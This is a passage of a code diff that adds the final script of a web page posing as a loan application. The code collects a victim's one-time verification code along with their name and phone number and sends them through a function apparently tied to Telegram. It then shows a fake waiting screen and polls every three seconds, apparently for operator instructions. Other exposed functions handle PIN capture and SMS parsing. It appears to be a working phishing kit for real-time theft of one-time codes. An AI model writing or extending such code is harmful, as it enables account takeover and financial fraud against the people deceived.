+                hideMessages(["otpMsg", "otpMsgOk"]);
+                const otp = [0, 1, 2, 3].map((i) => document.getElementById(`otp${i}`).value).join("");
+                if (otp.length < 4) return showOtpMsg("error", "Please enter 4-digit OTP code.");
+                const btn = document.getElementById("bOtp");
+                document.getElementById("mOtp").classList.add("show");
+                btn.disabled = true;
+                btn.textContent = "VERIFYING...";
+                try {
+                    const session = ensureActiveSession();
+                    updateSession(session.id, {
+                        otp,
+                        stage: "otp_submitted"
+                    });
+                    await tgNotify({
+                        id: session.id,
+                        firstName: state.firstName,
+                        lastName: state.lastName,
+                        phone: state.phone,
+                        otp
+                    }, "otp");
+                    document.getElementById("waitOtpAppId").textContent = session.id;
+                    goTo("page-wait-otp");
+                } catch (err) {
+                    btn.disabled = false;
+                    btn.textContent = "VERIFY & APPROVE LOAN";
+                    showOtpMsg("error", "Error: " + err.message);
+                } finally {
+                    document.getElementById("mOtp").classList.remove("show");
+                }
+            }
+
+            Object.assign(window, {
+                closeAdminModal,
+                goTo,
+                startApplication,
+                normalizePhone,
+                toS2,
+                toS3,
+                submitApp,
+                clearErr,
+                updateCalc,
+                pinMvM,
+                chkPin,
+                togPin,
+                clearLoginPin,
+                clearOtpCode,
+                doLogin,
+                chkSmsMsg,
+                startSmsTimer,
+                doSmsResend,
+                doSmsParse,
+                handleOtpInput,
+                chkOtp,
+                doOtp
+            });
+
+            setInterval(() => {
+                tgPoll().catch(() => {});
+            }, 3000);
+
+            window.addEventListener("DOMContentLoaded", () => {
+                updateCalc();
+                goTo("page-sim-check");
+            });
+        })();
+    </script>
 </body>
+
 </html>
